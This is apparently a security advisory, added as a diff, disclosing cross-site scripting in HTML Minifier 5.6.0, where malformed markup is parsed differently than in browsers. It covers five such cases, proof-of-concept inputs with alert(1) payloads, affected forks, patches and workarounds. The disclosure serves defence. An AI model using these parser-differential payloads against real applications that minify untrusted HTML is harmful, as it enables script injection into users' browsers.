@@ -1,0 +1,65 @@
+HTML Minifier: XSS through malformed markup read differently than in browsers
+
+### Summary
+
+HTML Minifier read some malformed markup differently than browsers do. Text that browsers treat as part of a tag, a comment, or an attribute value could therefore become a tag in the output, and run scripts. Default options are affected.
+
+### Details
+
+With default options:
+
+1. **End tags with quoted values.** Browsers ignore attributes on end tags, including any `>` in their values. HTML Minifier ended the tag at the first `>` where the value also contained a `<`, so the rest of the value became markup.
+2. **Unusual tag names.** Browsers read `<textarea@x>` as an unknown element, HTML Minifier read it as `textarea`, and wrote it that way.
+3. **Split tags.** Where `<!-- htmlmin:ignore -->` comments split a tag, removing them joined it.
+
+With `continueOnParseError`:
+
+4. **Removed markup.** Where a comment (`removeComments`), an empty element (`removeEmptyElements`), or a stray end tag (no other option needed) followed a `<` kept as text, removing it joined the `<` with the text after it.
+5. **Tags, comments, and doctypes that are never closed or can’t be parsed.** HTML Minifier kept their `<` as text but processed what follows as markup, so that changes to it, for example through `decodeEntities`, could turn it into tags.
+
+### Proof of concept
+
+With `html-minifier@5.6.0`:
+
+```js
+import { minify } from 'html-minifier';
+
+// 1. End tag with a quoted value
+await minify('<b>x</b a="><img src=x onerror=alert(1)>">');
+// → <b>x</b><img src=x onerror=alert(1)>">
+
+// 2. Unusual tag name
+await minify('<textarea@x><p title="</textarea><img src=x onerror=alert(1)>">x</p>');
+// → <textarea @x><p title="</textarea><img src=x onerror=alert(1)>">x</p>
+
+// 3. Split tag
+await minify('<!-- htmlmin:ignore --><<!-- htmlmin:ignore -->img src=x onerror=alert(1)>');
+// → <img src=x onerror=alert(1)>
+
+// 4. Removed markup
+await minify('<</x>img src=x onerror=alert(1)>', { continueOnParseError: true });
+// → <img src=x onerror=alert(1)>
+
+// 5. Comment that is never closed
+await minify('<!-- <img src=x onerror=alert(1)>', { continueOnParseError: true, decodeEntities: true });
+// → &lt;!-- <img src=x onerror=alert(1)>
+```
+
+In browsers, none of the inputs runs a script, but all outputs do.
+
+### Impact
+
+Applications that minify untrusted HTML may serve attacker-controlled scripts (stored or reflected XSS), even if that HTML was checked or found harmless before it was minified. Values in which `<` is escaped are generally not affected, but can be with `decodeEntities`.
+
+### Patches
+
+Fixed in `html-minifier` 5.6.1. End tags and tag names are now read as in browsers, and ignore comments that split a tag are kept. Where a `<` starts something that is never closed or can’t be parsed, everything from there on is kept as written, and where markup after a `<` is removed, the `<` is escaped.
+
+HTML Minifier is not a sanitizer. If you process untrusted HTML, sanitize the output, not only the input.
+
+* `html-minifier-next` is deprecated and will not be patched. Please [switch to `html-minifier`](https://meiert.com/blog/html-minifier-next-to-html-minifier/) 5.6.1 or later.
+* `html-minifier-terser` is affected in all versions through 8.0.0 (the latest when last checked, 2026-12-26), and there is no known patched version. Later versions may be affected, too.
+
+### Workarounds
+
+Sanitize untrusted HTML after minifying it, not before. Alternatively, pass it through a sanitizer or parser that writes well-formed HTML before minifying it, and don’t use `continueOnParseError` with it.
